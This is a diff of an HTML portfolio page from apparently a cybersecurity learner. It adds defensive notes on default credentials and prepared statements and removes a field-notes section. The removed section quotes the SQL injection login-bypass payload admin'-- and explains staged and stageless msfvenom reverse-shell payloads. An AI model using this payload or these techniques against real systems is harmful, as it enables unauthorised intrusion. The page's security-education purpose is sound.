+                            <h4 class="font-bold text-white font-mono uppercase mb-1">DEFAULT_CONFIGURATION_RISK</h4>
+                            <p>
+                                Across Tier 0 labs, the single most common attack vector was misconfigured or default credentials — Telnet with no password, Redis with no auth, FTP with anonymous access. Enforcing zero-trust network policies and mandatory authentication on deployment eliminates these entry points.
+                            </p>
+                        </div>
+                        <div class="p-4 rounded bg-surface-inset border border-white/5">
+                            <h4 class="font-bold text-white font-mono uppercase mb-1">PARAMETERIZED_QUERY_ENFORCEMENT</h4>
+                            <p>
+                                Authentication bypass via injection remains prominent wherever string concatenation is substituted for prepared statements. Enforcing Object-Relational Mappers (ORMs) or parameter binding across all endpoint layers is essential.
+                            </p>
+                        </div>
                     </div>
                 </div>
             </section>
-
-            <!-- FIELD_NOTES SECTION -->
-            <section id="field-notes" class="py-8 px-8 md:px-16 max-w-7xl mx-auto relative z-10 pb-24">
-                <div class="flex items-center gap-4 mb-10">
-                    <span class="w-1.5 h-1.5 bg-secondary-cyan shadow-[0_0_6px_#9cf0ff]"></span>
-                    <h2 class="text-xs font-black tracking-[0.5em] text-secondary-cyan uppercase">&gt; FIELD_NOTES // OBSERVATIONS</h2>
-                    <div class="h-px flex-1 bg-white/5 ml-4"></div>
-                </div>
-
-                <div class="grid grid-cols-1 md:grid-cols-2 gap-6">
-
-                    <!-- Note 1 -->
-                    <div class="bg-surface-inset border-l-2 border-secondary-cyan p-6 group hover:bg-surface-raised transition-all">
-                        <div class="flex items-center gap-3 mb-4">
-                            <span class="text-[7px] font-black tracking-widest text-secondary-cyan uppercase">NOTE_001</span>
-                            <span class="text-[7px] text-on-surface-variant opacity-30">// Default Credential Risk</span>
-                        </div>
-                        <p class="text-[10px] text-on-surface-variant leading-relaxed opacity-70">
-                            Across Tier 0 labs, the single most common attack vector was misconfigured or default credentials — Telnet with no password, Redis with no auth, FTP with anonymous access. These aren't theoretical risks; they're real-world attack surfaces found in production every day.
-                        </p>
-                    </div>
-
-                    <!-- Note 2 -->
-                    <div class="bg-surface-inset border-l-2 border-secondary-cyan p-6 group hover:bg-surface-raised transition-all">
-                        <div class="flex items-center gap-3 mb-4">
-                            <span class="text-[7px] font-black tracking-widest text-secondary-cyan uppercase">NOTE_002</span>
-                            <span class="text-[7px] text-on-surface-variant opacity-30">// SQL Injection Basics</span>
-                        </div>
-                        <p class="text-[10px] text-on-surface-variant leading-relaxed opacity-70">
-                            The Appointment machine demonstrated how a single unparameterized SQL query can collapse an entire authentication system. A payload like <span class="text-primary-neon font-mono">admin'--</span> is still surprisingly effective on legacy applications.
-                        </p>
-                    </div>
-
-                    <!-- Note 3 - MSFVenom -->
-                    <div class="bg-surface-inset border-l-2 border-secondary-cyan p-6 group hover:bg-surface-raised transition-all">
-                        <div class="flex items-center gap-3 mb-4">
-                            <span class="text-[7px] font-black tracking-widest text-secondary-cyan uppercase">NOTE_003</span>
-                            <span class="text-[7px] text-on-surface-variant opacity-30">// MSFVenom Payload Architecture</span>
-                        </div>
-                        <p class="text-[10px] text-on-surface-variant leading-relaxed opacity-70">
-                            <span class="text-primary-neon font-mono">msfvenom</span> consolidates payload generation and encoding into a single tool. The key distinction is <em>staged</em> vs <em>stageless</em> payloads — staged payloads (<span class="text-primary-neon font-mono">reverse_tcp</span>) send a small stager first that then pulls the full stage from the handler, reducing initial footprint. Stageless payloads (<span class="text-primary-neon font-mono">reverse_tcp_shell</span>) embed everything in the binary. Always match the payload architecture (<span class="text-primary-neon font-mono">x86 / x64</span>) to the target system to avoid segfaults on execution.
-                        </p>
-                    </div>
-                </div>
-            </section>
-
         </main>
 
         <!-- FOOTER -->
-        <footer id="main-footer" class="py-4 px-8 border-t border-white/5 flex justify-between items-center text-[10px] tracking-widest text-on-surface-variant/50 transition-all duration-300">
+        <footer id="main-footer" class="py-6 px-8 border-t border-white/5 flex flex-col sm:flex-row justify-between items-center text-[10px] tracking-widest text-on-surface-variant/50 font-mono mt-auto gap-4">
             <div>© 2026 NEWTON_TIWARI</div>
             <div class="flex gap-6">
-                <a href="https://github.com/Nwtnn" target="_blank" class="hover:text-primary-neon stepped-transition">GITHUB</a>
-                <a href="https://www.linkedin.com/in/newton-tiwari-7078a3263/" target="_blank" class="hover:text-primary-neon stepped-transition">LINKEDIN</a>
+                <a href="https://github.com/Nwtnn" target="_blank" rel="noopener noreferrer" class="hover:text-primary-neon stepped-transition">GITHUB</a>
+                <a href="https://www.linkedin.com/in/newton-tiwari-7078a3263/" target="_blank" rel="noopener noreferrer" class="hover:text-primary-neon stepped-transition">LINKEDIN</a>
+                <a href="mailto:Nwtntiwari@gmail.com" class="hover:text-primary-neon stepped-transition">EMAIL</a>
             </div>
         </footer>
 
